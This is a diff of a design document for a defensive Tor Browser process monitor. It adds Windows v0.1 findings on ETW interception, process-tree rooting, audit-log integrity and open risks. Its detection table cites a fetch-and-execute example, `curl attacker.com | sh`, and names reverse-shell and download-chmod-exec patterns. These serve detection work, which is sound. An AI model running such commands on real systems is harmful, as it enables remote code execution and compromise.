@@ -13,6 +13,12 @@
 > decision (§4.1.1), script-content inspection (§4.1.2c), process-tree tracking, visibility-loss
 > handling and failure modes (§4.1.9), a replay/evaluation harness (§4.1.10), a `config.toml`
 > schema (§4.1.11) and a stronger audit log (§4.1.7). Summary in §13; new open decisions D7–D13 in §12.
+>
+> **Revision v4 — implementation findings (Windows v0.1).** Windows roots processes by the
+> Tor Browser bundle path and tracks descendants. v0.1 has no sandbox, so gray-zone events
+> become low unresolved alerts. ETW is observe-only, command lines can be unavailable for
+> short-lived processes, L2 is unavailable, and the Windows log key has no ACL protection yet.
+> Summary in §13; implementation decisions D14–D17 are in §12.
 
 ---
 
@@ -154,6 +160,9 @@ are neither clearly clean (no evidence of badness) nor clearly bad.
 > never downgraded to Allow. "The sandbox saw nothing" is not evidence of safety — the jail has
 > no network, no dropped files and a different clock, so a staged payload can look clean (§4.1.5).
 > Only an exact, expiring user suppression can turn an unresolved event into Allow (§4.1.4).
+>
+> **Windows v0.1 has no sandbox.** The Detonate band therefore yields `Alert(Low)` tagged
+> `UNRESOLVED` (`PolicyOptions.sandbox_enabled = false`), never `Allow`.
 ### 4.1 Components
 
 #### 4.1.1 Interceptor
@@ -170,6 +179,11 @@ Events captured:
 - Shell invocations (`/bin/sh -c`, `cmd.exe /c`, PowerShell)
 - Network socket creation (secondary line of defense)
 - File writes to sensitive paths
+**Windows v0.1 implementation:** `ProcessSpawn` is the only process event emitted by the ETW
+interceptor; the monitor also emits `EventLoss` and `HookHeartbeat` meta-events.
+`FileWrite` and `SocketConnect` exist in the event schema, but no interceptor emits them.
+L0 rules for those kinds are loaded and validated but not evaluated until `RawEvent` carries
+a `target` field (D16).
 **Enforcement point — what the interceptor can actually do.** *Observing* a call and
 *holding or denying* it are different capabilities, and the design must not promise the second
 where only the first exists:
@@ -187,11 +201,20 @@ of a replayed copy — the original command has already run. Gating (`--block-mo
 possible for fast in-kernel denies (L0 hash/path rules via BPF-LSM) or by launching the
 browser under seccomp user-notify. See §12 D7 and D8.
 
-**Process-tree scope.** The monitored set is *the browser, the Tor daemon and the pluggable
-transports*, tracked by **cgroup or session id plus the parent chain** — not by PID alone. A
-child that double-forks or whose parent exits is reparented to init and would silently leave a
-PID tree; cgroup/session membership keeps it in scope. Events from the Tor daemon and transports
-run through the same layers (inside the bundle, L1 adds nothing).
+**Process-tree scope.** On Windows, any process whose image is inside a registered Tor Browser
+bundle directory is an automatic root. Roots and bundle directories can be added at runtime.
+Dead or unqueryable roots are skipped and counted; they do not make monitor startup fatal.
+Children of tracked processes remain tracked after the parent exits so late ETW child-start
+events stay in scope. Process-start and process-stop events carry creation times. Bundle-path
+rooting avoids requiring a particular launcher PID to be available as a root (D14). The Linux
+design remains cgroup/session id plus the parent chain.
+
+**Windows notes:**
+- NT device paths are normalized to drive paths when a mapping is available.
+- `RawEvent.calling_address` is `0`, so L2 is unavailable through Windows ETW.
+- Command-line lookup is best-effort; short-lived or inaccessible processes can lose it and
+  receive the `CMDLINE_UNAVAILABLE` tag (D15).
+- ETW is observe-only; Detours is not used.
 
 #### 4.1.2 Analyzer
 Receives raw event structs from the Interceptor and classifies them.
@@ -227,14 +250,18 @@ Tor Browser version**):
 7. **Missing capability is a signal, not silence.** If a layer cannot run (NLP model absent,
    memory map unreadable, events lost) the event gets a tag (`NLP_UNAVAILABLE`, `EVENT_LOSS`, …)
    and a small configured weight; it is never treated as "clean" (§4.1.9).
+8. A critical hit also sets `CRITICAL_HIT`; Policy and suppression matching test this tag,
+   never `score == 1.0`.
+9. `HASH_UNAVAILABLE`, `CMDLINE_UNAVAILABLE` and `PARENT_UNKNOWN` are visibility tags with
+   weight 0 in v0.1. `UNRESOLVED` is added by Policy.
 
 **Classification pipeline — 6 layers + NLP:**
 
 | Layer | What it checks | Version-keyed? | Catches |
 |-------|---------------|----------------|---------|
 | **L0 — Known threats** | Known-bad hashes, IOCs (IP/domain), structural rules (browser spawns a shell, exec from a temp dir, write to a persistence location) | No | Known payloads, classic post-exploit behavior |
-| **L1 — Provenance** | Signals about the executable itself: outside the Tor Browser bundle, very recently created/modified | No | Dropped or swapped binaries, fake "tor-browser-crash-reporter" |
-| **L2 — Context** | Which memory region made the call: anonymous, writable+executable, deleted or memfd-backed | No | Code injected into the browser process |
+| **L1 — Provenance** | Inside the monitored tree but outside the bundle directory (lexical, case-insensitive comparison on Windows), or executable very recently created/modified; not valid in the interceptor's debug forward-everything mode | No | Dropped or swapped binaries, fake "tor-browser-crash-reporter" |
+| **L2 — Context** | Which memory region made the call: anonymous, writable+executable, deleted or memfd-backed (not available on Windows via ETW) | No | Code injected into the browser process |
 | **L3a — Argument (regex)** | Known-bad patterns in command arguments (`threats/patterns.toml`) | No | `bash -c "curl attacker.com \| sh"` |
 | **L3b — NLP classifier** | Semantic intent of the command regardless of obfuscation | No | Base64-encoded reverse shell, disguised key exfil |
 | **L4 — Known-bad sequencing** | Ordering rules (`threats/sequences.toml`); multi-event reasoning lives in the Temporal Correlator | No | wget → chmod → exec chains |
@@ -250,6 +277,10 @@ Tor Browser version**):
 | L3a / L3b | ✓ (command line) | – | – |
 | L4 | ✓ | ✓ | ✓ |
 | L5 | ✓ | ✓ | ✓ |
+
+In v0.1, L0 evaluates hashes and `process_spawn` structural rules only.
+`file_write`, `socket_connect` and IOC rules are loaded and validated but not evaluated yet
+because `RawEvent` has no `target` field (D16).
 
 **Why each layer matters — attacker bypass scenarios:**
 
@@ -444,6 +475,10 @@ Applies the final decision: `ALLOW`, `DETONATE`, `ALERT`, or (opt-in) `BLOCK`.
   expiry (default 30 days, maximum 90). A suppression only changes the *decision*; the
   true score and the suppression id are both written to the audit log. A suppression
   **never** applies to a `critical` L0 hit or to a `SANDBOX_EVASION` tag.
+  A v0.1 gray-zone event has no sandbox verdict and becomes `Alert (low)` tagged `UNRESOLVED`.
+  `grabe allow` refuses suppressions when the command line is empty/unavailable, the parent
+  executable is empty/unknown, a matched field may be truncated, or the event has
+  `CRITICAL_HIT` / `SANDBOX_EVASION`.
   A suppression also **never** applies when any of the matched fields may have been
   truncated: a field is treated as truncated when its truncation marker is set, or (for
   fields without a marker) when its length reaches its capacity (`cmdline` 4096 bytes,
@@ -521,6 +556,15 @@ Writes every intercepted event to an append-only log:
 - Out of scope: an attacker who already has root can still wipe the log — the chain makes that
   visible only if an off-box or later-verified anchor exists (§12 D11)
 - Rotation with configurable size/time limits
+- **On-disk shape:** each JSONL line is `{seq, record, prev_hmac, hmac}`. Record variants are
+  `Event`, `EventLoss`, `DaemonRestarted`, `HookHeartbeatLost`, `NlpUnavailable`,
+  `ThreatListLoaded` and `ThreatListRejected`.
+- `grabe log verify` prints the last sequence and HMAC for an off-box checkpoint. Without
+  an external checkpoint, deleting trailing lines is not detectable (D11).
+- After a write error the logger is marked broken; the daemon buffers records, reopens the
+  logger, then flushes them in order. A successful reopen resumes from the recovered chain state.
+- On Windows the key file ACL is not checked; code running as the same user may read it.
+  Running as a service identity with a restricted ACL is Phase 4 (D17).
 
 #### 4.1.8 Alert UI
 - System tray notification on block/alert
@@ -540,16 +584,18 @@ A monitor that fails silently is worse than none. Principle: **fail-open for enf
 | Threat list invalid on reload | Loader validation | Keep the previous set; log `ThreatListRejected` |
 | Log write fails / disk full | Write error | Alert; keep an in-memory ring; do not stop monitoring |
 | Block-mode and the hook is lost | As above | Fail-open for blocking, loud alert. Fail-closed lockdown is an open question (§12 D9) |
+| Windows monitor heartbeat missing | No kernel-side counter; timeout after monitor start or after heartbeat stops | Alert and log `HookHeartbeatLost` after `heartbeat_timeout_secs` |
+| Logger write failure | Write error | Bounded in-memory ring; one alert per outage; reopen then flush in order; overflow is recorded as `EventLoss` |
 
 #### 4.1.10 Evaluation & replay harness
 
 Every weight and threshold in these documents is an **initial guess**. The harness is what
 turns guesses into numbers; without it Phase 1 tuning has nothing to run on.
 
-- **Recorder:** captures `RawEvent` streams from real benign Tor Browser sessions (opt-in,
-  local only, redactable) into JSONL.
-- **Replay:** feeds a recorded or fixture stream through Analyzer + Policy with a chosen
-  `threats/` and `config.toml`, offline and deterministic.
+- **Recorder (planned):** capture `RawEvent` streams from real benign Tor Browser sessions
+  (opt-in, local only, redactable) into JSONL.
+- **Replay (planned):** feed a recorded or fixture stream through Analyzer + Policy with a
+  chosen `threats/` and `config.toml`, offline and deterministic.
 - **Reports:** score histogram, **gray-zone rate**, per-rule hit counts, list of benign events
   that scored ≥ 0.2 (false-positive candidates), and the **miss rate** on exploit corpora.
 - **Corpora:** (1) recorded benign sessions, (2) known exploit payload fixtures, (3) a
@@ -563,6 +609,9 @@ One schema, owned by a shared `grabe-config` crate (implementation plan). Sectio
 `sandbox_timeout`, `event_loss`, `combine`), `[correlator]` (windows, per-tree event cap),
 `[sandbox]` (timeout, detonation rate limit), `[logger]` (rotation, retention). Unknown keys are
 rejected; thresholds are validated (`allow_below < detonate_up_to`).
+
+`[daemon]` defaults in `config/config.toml`: `drop_burst_per_min = 20`,
+`heartbeat_timeout_secs = 5`, `memory_ring_events = 4096`.
 
 ---
 
@@ -605,34 +654,37 @@ sequenceDiagram
 ## 6. Implementation Phases
 
 ### Phase 0 — Research & Proof of Concept
-- [ ] Compile the seed known-threat list (`threats/`): documented Tor Browser/Firefox exploit payload behavior, GTFOBins-style argument patterns, structural rules from §3; define the TOML schemas (see the implementation plan, `grabe-analyzer`)
+- [x] Compile and load the seed known-threat list (`threats/`); define and validate the TOML schemas (see the implementation plan, `grabe-analyzer`)
 - [ ] Choose interception technology per OS (eBPF first on Linux)
 - [ ] Build a minimal "log everything" interceptor with no blocking
 - [ ] Decide the enforcement mechanism per OS (§4.1.1, §12 D7/D8) and write the decision down
-- [ ] Define the `config.toml` schema and the `EventLoss` / heartbeat meta-events (§4.1.9, §4.1.11)
+- [x] Define the `config.toml` schema and the `EventLoss` / heartbeat meta-events (§4.1.9, §4.1.11)
 
 ### Phase 1 — Core Interceptor (MVP) — **Log + Alert only, no blocking**
 > v1 decision: grabe will **never block** in the first release. It logs and alerts.
 > This eliminates false-positive risk while building confidence in the detection layers.
 
-- [ ] Implement process-spawn interception for **Linux** (eBPF via `aya`) **in parallel with**
-- [ ] Implement process-spawn interception for **Windows** (ETW + `NtCreateProcess` hook)
-- [ ] Build the event serialization format (shared between both platforms)
-- [ ] Build the Analyzer with L0 (known threats), L1 (provenance) and L3a (regex) only
-- [ ] Build the threat-list loader: validation, hot-reload, SHA-256 of every file logged on load
-- [ ] Build the Policy Engine (ALERT-only mode — no BLOCK action in v1)
-- [ ] Write events to a local append-only log file
-- [ ] Track the process tree by cgroup/session + parent chain, not PID alone (§4.1.1)
-- [ ] Count dropped events and emit `EventLoss`; kernel-side heartbeat + 5 s outage alert (§4.1.9)
+- [ ] Implement process-spawn interception for **Linux** (eBPF via `aya`)
+- [x] Implement process-spawn interception for **Windows** (ETW; observe-only)
+- [x] Build the event serialization format (shared schema)
+- [x] Build the Analyzer with L0 hashes/structural rules, L1 provenance and L3a regex
+- [x] Build the threat-list loader: validation, hot-reload, SHA-256 of every file logged on load
+- [x] Build the Policy Engine (v0.1 has no sandbox; gray-zone decisions are low unresolved alerts)
+- [x] Write events to a local append-only HMAC-chained log file
+- [x] Track Windows process roots and descendants, including bundle-path auto-roots
+- [x] Count Windows ETW dropped events and emit `EventLoss`; supervise the ETW session and emit heartbeat events (§4.1.9)
+- [x] Generate the log HMAC key randomly and hash-chain entries (§4.1.7)
+- [x] Bundle-path rooting (Windows)
+- [x] NT device-path normalization (Windows)
+- [x] `grabe-cli` (status, log, suppression, threats, config and version commands)
 - [ ] Build the recorder and replay harness; record benign sessions and measure the gray-zone rate (§4.1.10)
-- [ ] Generate the log HMAC key randomly and hash-chain entries (§4.1.7)
 
 ### Phase 2 — NLP Classifier & Temporal Correlator
 - [ ] Train/fine-tune the NLP command classifier (CodeBERT base, shell threat dataset)
 - [ ] Integrate L3b NLP into the Analyzer pipeline
 - [ ] Implement the Temporal Correlator (sliding window, fragment reassembly)
 - [ ] System tray alert UI (Tauri)
-- [ ] `grabe status` CLI command
+- [x] `grabe status` CLI command (reports disk/key/log/suppression state; daemon liveness is not implemented)
 - [ ] Script-content inspection feeding L3a/L3b (§4.1.2c)
 
 ### Phase 3 — Sandbox Detonation
@@ -709,6 +761,12 @@ sequenceDiagram
 | 22 | **Silent loss of visibility** — hook detached, daemon dead, model missing | High | Heartbeats, watchdog, tagged degradation, tray status (§4.1.9) |
 | 23 | **Script content unseen** — command line hides the payload (`sh /tmp/x`) | Medium | Script-content inspection (§4.1.2c) |
 | 24 | **Uncalibrated weights** — every number is a guess | Medium | Replay harness as a release gate (§4.1.10) |
+| 25 | **Windows short-lived processes lose their command line** | Medium | Best-effort process query; `CMDLINE_UNAVAILABLE`; evaluate an additional source after replay data (D15) |
+| 26 | **Windows log key readable by same-user code** | High | Service identity and restricted ACL in Phase 4 (D17) |
+| 27 | **L0 hash limits** — after-the-fact image path, modification time but not change time in cache key, and executables over the 64 MiB cap are not hashed | Medium | Keep L0 as one signal; improve file identity and cap handling in later hardening |
+| 28 | **Trailing-line deletion is not detectable without an external checkpoint** | High | Export last sequence and HMAC from `grabe log verify`; retain an off-box checkpoint (D11) |
+| 29 | **Suppression could match truncated fields** | Medium | Capacity and truncation-marker checks prevent matching; policy tests cover capacity and marker cases |
+| 30 | **Debug forward-everything mode invalidates L1 and replay tuning** | Medium | Keep the mode explicit; exclude debug-mode data from replay tuning |
 
 ---
 
@@ -722,6 +780,7 @@ sequenceDiagram
 - A default-deny / allow-list enforcement mode (see §12 D4)
 - Protecting the audit log from an attacker who already has root (detectable only with an anchor — §12 D11)
 - Full-system EDR: grabe monitors the Tor Browser tree, not every process on the host
+- Windows service, ACLs and key protection: Phase 4
 
 ---
 
@@ -748,14 +807,10 @@ sequenceDiagram
 
 ## 11. Next Steps
 
-1. **Set up the Rust workspace** — `grabe-interceptor`, `grabe-analyzer`, `grabe-nlp`, `grabe-correlator`, `grabe-sandbox`, `grabe-cli`, `grabe-ui`
-2. **Compile the seed known-threat list** — `threats/*.toml` (schemas in the implementation plan, `grabe-analyzer`)
-3. **Write a Phase 1 spike** — a minimal eBPF program that logs every `execve` from Tor Browser
-4. **Collect the NLP training dataset** — real shell attack payloads (from CTF writeups, exploit DBs, red-team repos) + benign commands from Tor Browser operation
-5. **Benchmark the NLP model** — confirm <5 ms inference on target hardware before committing
-6. **Write the enforcement-point decision record** — what each OS can observe vs. hold (§4.1.1, D7/D8)
-7. **Build the recorder + replay harness early** — weights and the gray-zone rate cannot be tuned without it (§4.1.10)
-8. **Define `config.toml`** in `grabe-config` before any crate hard-codes a weight (§4.1.11)
+1. Record benign Windows sessions and build the recorder/replay path; tune weights against the measured gray-zone rate, including the `conhost.exe` outside-bundle L1 score of 0.3.
+2. Add a `target` field to `RawEvent` and implement file-write and socket event sources so L0 can evaluate those rules and IOCs (D16).
+3. Implement the Temporal Correlator after the event schema can carry the required file and socket signals.
+4. Wire the Linux interceptor into the daemon; the current non-Windows source is pending and the Linux interceptor remains unwired.
 
 ---
 
@@ -780,6 +835,10 @@ sequenceDiagram
 | D11 | Log key, anchor and storage | Random 32-byte root-only key + hash chain. Anchor (TPM / off-box checkpoint) and encryption at rest later | Phase 4 |
 | D12 | Script-content inspection scope | ≤ 64 KiB, only files executed/interpreted within the Correlator window or named in interpreter arguments | Phase 2 |
 | D13 | Does a lone L1 "recent exe" (+0.2) reach Detonate? | Yes, by the exact bands (`0.2 ≤ score`); check the gray-zone rate in replay and adjust the weight, not the band | Phase 1 replay |
+| D14 | How should Windows scope survive the Firefox launcher exit? | Treat any process image inside the registered Tor Browser bundle directory as an auto-root; roots and bundle directories can be added at runtime. This avoids depending on PID restart tracking for the launcher. | Windows attach/restart observations |
+| D15 | How should Windows recover command lines missed for short-lived processes? | Investigate Windows process-creation audit events or a kernel hook as a second source. Interim option: add a weight for interpreters whose command line is unreadable; decide after replay data. | Replay data and Windows event-source spike |
+| D16 | How should FileWrite and SocketConnect carry matching inputs? | Add a `target` field to `RawEvent` for file-write paths and socket destinations. Domain IOCs also need a DNS event source. | Before L0 evaluates file-write rules or socket IOCs |
+| D17 | How should the Windows audit key be protected? | Run as a Windows service identity with a restricted ACL; Phase 4. | Phase 4 hardening |
 
 ---
 
@@ -794,6 +853,11 @@ sequenceDiagram
 - **Added:** visibility and failure modes (§4.1.9); replay/evaluation harness (§4.1.10); `config.toml` schema (§4.1.11).
 - **Changed:** audit log — random key (not machine id), hash chain, privacy and retention (§4.1.7).
 - **Changed:** risk #7 (the 2–5% gray-zone figure retired); new risks #16–#24; new metrics; new decisions D7–D13; phases and next steps updated.
+**v4 — implementation findings (Windows v0.1)**
+- **Added:** bundle-path auto-rooting, runtime root and bundle registration, process-tree behavior and Windows ETW limitations (§4.1.1; D14/D15).
+- **Clarified:** v0.1 has no sandbox, so the Detonate band produces `Alert (low)` tagged `UNRESOLVED`; L0 file-write and socket rules remain deferred until `RawEvent.target` exists (§4, §4.1.2; D16).
+- **Added:** Windows key ACL gap, audit-line shape and checkpoint limit, monitor heartbeat and logger recovery behavior (§4.1.7, §4.1.9; D17).
+- **Updated:** implementation phases, risks #25–#30, out-of-scope Windows service protection, and next steps to match the repository.
 **v2 — allow-list replaced by a known-threat list (denylist)**
 - Removed the old per-version known-good file and the generic fallback.
 - Added **L0 — Known threats** (hashes, IOCs, structural rules) backed by `threats/`.
